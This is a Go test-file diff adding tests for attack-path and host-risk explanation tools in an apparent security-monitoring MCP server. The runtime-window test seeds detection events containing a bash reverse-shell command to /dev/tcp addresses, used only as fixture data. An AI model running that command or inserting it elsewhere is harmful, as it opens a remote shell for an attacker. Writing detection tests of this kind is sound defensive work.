@@ -353,6 +353,8 @@ func TestInitializeAndToolsList(t *testing.T) {
 		"list_hosts":                true,
 		"get_host_detail":           true,
 		"get_attack_surface":        true,
+		"get_attack_paths":          true,
+		"explain_host_risk":         true,
 		"search_inventory":          true,
 		"assess_cve":                true,
 		"list_findings":             true,
@@ -2209,6 +2211,8 @@ func TestEveryPermissionGatedToolRequiresItsPermission(t *testing.T) {
 		{"list_hosts", models.PermHostsRead},
 		{"get_host_detail", models.PermHostsRead},
 		{"get_attack_surface", models.PermHostsRead},
+		{"get_attack_paths", models.PermFindingsRead},
+		{"explain_host_risk", models.PermHostsRead},
 		{"list_findings", models.PermFindingsRead},
 		{"search_inventory", models.PermHostsRead},
 		{"assess_cve", models.PermFindingsRead},
@@ -2240,8 +2244,8 @@ func TestEveryPermissionGatedToolRequiresItsPermission(t *testing.T) {
 		{"delete_wakeup", models.PermAlertsWrite},
 		{"test_wakeup", models.PermAlertsWrite},
 	}
-	if len(cases) != 33 {
-		t.Fatalf("permission-gated tool count = %d, want 33", len(cases))
+	if len(cases) != 35 {
+		t.Fatalf("permission-gated tool count = %d, want 35", len(cases))
 	}
 	for _, tc := range cases {
 		_, text, isErr := callTool(t, s, token, tc.tool, map[string]any{})
@@ -3231,6 +3235,7 @@ func TestMCPPrompts(t *testing.T) {
 		"--enable-logs", "--enable-ebpf", "--canary-path",
 		"env", "role", "region", "owner", "tier",
 		"upsert_alert_channel", "upsert_wakeup", "repeat_mode", "once",
+		"default_alert_severity", "critical", "high", "medium", "low",
 		"get_agent_install_command", "approve_pairing", "list_hosts",
 		"get_fleet_overview", "get_compliance_summary", "get_crypto_posture",
 	} {
@@ -3259,6 +3264,8 @@ func TestMCPPrompts(t *testing.T) {
 		"Workspace: ws_demo", "upsert_alert_channel", "upsert_wakeup",
 		"openclaw", "hermes", "agent_webhook", "repeat_mode", "once",
 		"include_mcp_token", "test_wakeup", "list_wakeups",
+		"default_alert_severity", "critical", "high", "medium", "low",
+		"kev_promoted", "epss_spike",
 	} {
 		if !strings.Contains(alerts, needle) {
 			t.Errorf("setup_alerts_and_wakeups prompt missing %q", needle)
@@ -3675,5 +3682,256 @@ func TestTagFiltering(t *testing.T) {
 		if !isErr {
 			t.Errorf("%s accepted an invalid tag filter: %s", tool, text)
 		}
+	}
+}
+
+func seedGraphHost(t *testing.T, st store.Store, id, hostname string, tags map[string]string, public bool) models.Host {
+	t.Helper()
+	ctx := context.Background()
+	now := time.Now().UTC().Truncate(time.Second)
+	host := models.Host{
+		ID: id, WorkspaceID: models.DefaultWorkspaceID, Hostname: hostname, Tags: tags,
+		OS: "linux", Status: models.HostStatusOnline, LastHeartbeatAt: now, CreatedAt: now,
+	}
+	if err := st.UpsertHost(ctx, host); err != nil {
+		t.Fatalf("seed graph host: %v", err)
+	}
+	ports := []models.ListeningSocket{}
+	if public {
+		ports = append(ports, models.ListeningSocket{
+			Protocol: "tcp", BindAddress: "0.0.0.0", Port: 6379, Process: "redis-server", User: "redis", Public: true,
+		})
+	}
+	snap := models.Snapshot{
+		ID: "snap_" + id, WorkspaceID: models.DefaultWorkspaceID, HostID: id, CollectedAt: now,
+		Facts: models.SnapshotFacts{
+			Host:     models.HostMetadata{Hostname: hostname, OS: "linux"},
+			Ports:    ports,
+			Firewall: models.FirewallPosture{Backend: "ufw", Active: false, DefaultInbound: "allow"},
+		},
+	}
+	if err := st.CreateSnapshot(ctx, snap); err != nil {
+		t.Fatalf("seed graph snapshot: %v", err)
+	}
+	host.LatestSnapshotID = snap.ID
+	host.LastSnapshotAt = &snap.CollectedAt
+	if err := st.UpsertHost(ctx, host); err != nil {
+		t.Fatalf("update graph host: %v", err)
+	}
+	return host
+}
+
+func seedGraphCVEFinding(t *testing.T, st store.Store, hostID, id string, severity models.Severity, cve string) {
+	t.Helper()
+	now := time.Now().UTC().Truncate(time.Second)
+	if _, err := st.ReplaceHostFindings(context.Background(), models.DefaultWorkspaceID, hostID, []models.Finding{{
+		ID: id, Fingerprint: id, RuleID: analyzer.RuleCVEPackage, Category: models.CategoryCVE,
+		Severity: severity, Status: models.FindingStatusOpen, Title: "Vulnerable redis package",
+		Description: "A public service runs a vulnerable package.", Remediation: "Upgrade the package and restart the service.",
+		Service: "redis-server", Port: 6379, CVEIDs: []string{cve},
+		Evidence: map[string]any{"exposed": true}, FirstSeenAt: now, LastSeenAt: now,
+	}}, now); err != nil {
+		t.Fatalf("seed graph finding: %v", err)
+	}
+}
+
+func TestGetAttackPaths(t *testing.T) {
+	s, st, a := newTestServer(t)
+	prod := seedGraphHost(t, st, "hst_path_prod", "prod-api", map[string]string{"env": "prod", "role": "api"}, true)
+	dev := seedGraphHost(t, st, "hst_path_dev", "dev-worker", map[string]string{"env": "dev", "role": "worker"}, true)
+	seedGraphCVEFinding(t, st, prod.ID, "fnd_path_prod", models.SeverityCritical, "CVE-2024-3094")
+	seedGraphCVEFinding(t, st, dev.ID, "fnd_path_dev", models.SeverityHigh, "CVE-2024-9999")
+
+	token := createKey(t, a, "findings-reader", models.PermFindingsRead)
+
+	result, text, isErr := callTool(t, s, token, "get_attack_paths", map[string]any{})
+	if isErr {
+		t.Fatalf("get_attack_paths error: %s", text)
+	}
+	if result["total_hosts"] != float64(2) || result["total_paths"] != float64(2) {
+		t.Fatalf("unfiltered response = %+v, want 2 hosts and 2 paths", result)
+	}
+	hostsSeen := map[string]bool{}
+	for _, raw := range asSlice(t, result["paths"]) {
+		hostsSeen[asMap(t, raw)["host_id"].(string)] = true
+	}
+	if !hostsSeen[prod.ID] || !hostsSeen[dev.ID] {
+		t.Errorf("unfiltered paths hosts = %v, want both prod and dev", hostsSeen)
+	}
+
+	result, text, isErr = callTool(t, s, token, "get_attack_paths", map[string]any{"tags": map[string]string{"env": "prod"}})
+	if isErr {
+		t.Fatalf("get_attack_paths tags error: %s", text)
+	}
+	if result["total_hosts"] != float64(1) {
+		t.Errorf("tag-filtered total_hosts = %v, want 1", result["total_hosts"])
+	}
+	for _, raw := range asSlice(t, result["paths"]) {
+		if got := asMap(t, raw)["host_id"]; got != prod.ID {
+			t.Errorf("tag-filtered path host = %v, want %s", got, prod.ID)
+		}
+	}
+
+	for _, hostRef := range []string{prod.ID, "PROD-API"} {
+		result, text, isErr = callTool(t, s, token, "get_attack_paths", map[string]any{"host_id": hostRef})
+		if isErr {
+			t.Fatalf("get_attack_paths host_id %q error: %s", hostRef, text)
+		}
+		paths := asSlice(t, result["paths"])
+		if result["total_hosts"] != float64(1) || len(paths) != 1 {
+			t.Fatalf("host_id %q response = %+v, want one host and one path", hostRef, result)
+		}
+		if got := asMap(t, paths[0])["host_id"]; got != prod.ID {
+			t.Errorf("host_id %q path host = %v, want %s", hostRef, got, prod.ID)
+		}
+	}
+
+	result, text, isErr = callTool(t, s, token, "get_attack_paths", map[string]any{"severity": "critical"})
+	if isErr {
+		t.Fatalf("get_attack_paths severity error: %s", text)
+	}
+	criticalPaths := asSlice(t, result["paths"])
+	if len(criticalPaths) == 0 {
+		t.Fatal("severity filter returned no critical paths")
+	}
+	for _, raw := range criticalPaths {
+		path := asMap(t, raw)
+		if path["severity"] != string(models.SeverityCritical) {
+			t.Errorf("severity-filtered path severity = %v, want critical", path["severity"])
+		}
+		if path["host_id"] == dev.ID {
+			t.Errorf("severity filter included non-critical dev path: %+v", path)
+		}
+	}
+
+	result, text, isErr = callTool(t, s, token, "get_attack_paths", map[string]any{"limit": 1})
+	if isErr {
+		t.Fatalf("get_attack_paths limit error: %s", text)
+	}
+	if paths := asSlice(t, result["paths"]); len(paths) != 1 {
+		t.Errorf("limit paths = %d, want 1", len(paths))
+	}
+	if result["total_paths"] != float64(2) {
+		t.Errorf("limit total_paths = %v, want pre-limit 2", result["total_paths"])
+	}
+
+	denied := createKey(t, a, "hosts-reader", models.PermHostsRead)
+	_, text, isErr = callTool(t, s, denied, "get_attack_paths", map[string]any{})
+	if !isErr || text != "forbidden: missing permission findings:read" {
+		t.Errorf("get_attack_paths denied error = %q isError = %v", text, isErr)
+	}
+
+	if _, text, isErr = callTool(t, s, token, "get_attack_paths", map[string]any{"tags": map[string]string{"bad key": "v"}}); !isErr {
+		t.Errorf("get_attack_paths accepted an invalid tag filter: %s", text)
+	}
+}
+
+func TestExplainHostRisk(t *testing.T) {
+	s, st, a := newTestServer(t)
+	risky := seedGraphHost(t, st, "hst_explain_risky", "risky-web", map[string]string{"env": "prod"}, true)
+	clean := seedGraphHost(t, st, "hst_explain_clean", "clean-web", nil, false)
+	seedGraphCVEFinding(t, st, risky.ID, "fnd_explain_risky", models.SeverityCritical, "CVE-2024-3094")
+
+	token := createKey(t, a, "hosts-reader", models.PermHostsRead)
+
+	for _, hostRef := range []string{risky.ID, "RISKY-WEB"} {
+		result, text, isErr := callTool(t, s, token, "explain_host_risk", map[string]any{"host_id": hostRef})
+		if isErr {
+			t.Fatalf("explain_host_risk %q error: %s", hostRef, text)
+		}
+		if result["host_id"] != risky.ID || result["hostname"] != risky.Hostname {
+			t.Errorf("explain_host_risk %q identity = %v/%v", hostRef, result["host_id"], result["hostname"])
+		}
+		if result["risk_level"] != string(models.SeverityCritical) {
+			t.Errorf("explain_host_risk %q risk_level = %v, want critical", hostRef, result["risk_level"])
+		}
+		if paths := asSlice(t, result["attack_paths"]); len(paths) == 0 {
+			t.Errorf("explain_host_risk %q returned no attack paths", hostRef)
+		}
+		if nodes := asSlice(t, result["nodes"]); len(nodes) == 0 {
+			t.Errorf("explain_host_risk %q returned no graph nodes", hostRef)
+		}
+		if remediation := asSlice(t, result["top_remediation"]); len(remediation) == 0 {
+			t.Errorf("explain_host_risk %q returned no remediation", hostRef)
+		}
+	}
+
+	result, text, isErr := callTool(t, s, token, "explain_host_risk", map[string]any{"host_id": clean.ID})
+	if isErr {
+		t.Fatalf("explain_host_risk clean error: %s", text)
+	}
+	if result["risk_level"] != string(models.SeverityInfo) {
+		t.Errorf("clean risk_level = %v, want info", result["risk_level"])
+	}
+	if paths := asSlice(t, result["attack_paths"]); len(paths) != 0 {
+		t.Errorf("clean attack_paths = %v, want empty", paths)
+	}
+	if summary, _ := result["summary"].(string); !strings.Contains(summary, "No cross-layer attack paths") {
+		t.Errorf("clean summary = %q", summary)
+	}
+
+	if _, text, isErr = callTool(t, s, token, "explain_host_risk", map[string]any{"host_id": "does-not-exist"}); !isErr || !strings.Contains(text, "host not found") {
+		t.Errorf("explain_host_risk missing host error = %q isError = %v", text, isErr)
+	}
+	if _, text, isErr = callTool(t, s, token, "explain_host_risk", map[string]any{}); !isErr || !strings.Contains(text, "host_id is required") {
+		t.Errorf("explain_host_risk missing arg error = %q isError = %v", text, isErr)
+	}
+
+	denied := createKey(t, a, "findings-reader", models.PermFindingsRead)
+	_, text, isErr = callTool(t, s, denied, "explain_host_risk", map[string]any{"host_id": risky.ID})
+	if !isErr || text != "forbidden: missing permission hosts:read" {
+		t.Errorf("explain_host_risk denied error = %q isError = %v", text, isErr)
+	}
+}
+
+func TestExplainHostRiskRuntimeWindow(t *testing.T) {
+	ls, err := logstore.NewParquetStore(t.TempDir())
+	if err != nil {
+		t.Fatalf("open parquet log store: %v", err)
+	}
+	t.Cleanup(func() { _ = ls.Close() })
+
+	s, st, a := newTestServerWithLogStore(t, ls)
+	ctx := context.Background()
+	now := time.Now().UTC().Truncate(time.Second)
+	wid := models.DefaultWorkspaceID
+
+	recent := seedGraphHost(t, st, "hst_runtime_recent", "recent-1", nil, false)
+	stale := seedGraphHost(t, st, "hst_runtime_stale", "stale-1", nil, false)
+
+	recentEvent := runtimeDetection(wid, recent.ID, recent.Hostname, "rt_explain_recent", models.RuntimeKindExec,
+		"bash", "/usr/bin/bash", "bash -i >& /dev/tcp/198.51.100.88/4444 0>&1", now.Add(-time.Hour))
+	staleEvent := runtimeDetection(wid, stale.ID, stale.Hostname, "rt_explain_stale", models.RuntimeKindExec,
+		"bash", "/usr/bin/bash", "bash -i >& /dev/tcp/198.51.100.89/4444 0>&1", now.Add(-25*time.Hour))
+	if err := ls.Append(ctx, wid, []models.SecurityLogEvent{
+		ebpf.EventToLogEvent(recentEvent),
+		ebpf.EventToLogEvent(staleEvent),
+	}); err != nil {
+		t.Fatalf("append runtime events: %v", err)
+	}
+
+	token := createKey(t, a, "hosts-reader", models.PermHostsRead)
+
+	result, text, isErr := callTool(t, s, token, "explain_host_risk", map[string]any{"host_id": recent.Hostname})
+	if isErr {
+		t.Fatalf("explain_host_risk recent error: %s", text)
+	}
+	paths := asSlice(t, result["attack_paths"])
+	if len(paths) != 1 {
+		t.Fatalf("recent attack_paths = %d, want 1", len(paths))
+	}
+	if kind := asMap(t, paths[0])["kind"]; kind != string(models.AttackPathActiveIntrusion) {
+		t.Errorf("recent path kind = %v, want %s", kind, models.AttackPathActiveIntrusion)
+	}
+	if result["risk_level"] != string(models.SeverityCritical) {
+		t.Errorf("recent risk_level = %v, want critical", result["risk_level"])
+	}
+
+	result, text, isErr = callTool(t, s, token, "explain_host_risk", map[string]any{"host_id": stale.ID})
+	if isErr {
+		t.Fatalf("explain_host_risk stale error: %s", text)
+	}
+	if paths := asSlice(t, result["attack_paths"]); len(paths) != 0 {
+		t.Errorf("stale attack_paths = %d, want 0 outside the 24h window", len(paths))
 	}
 }
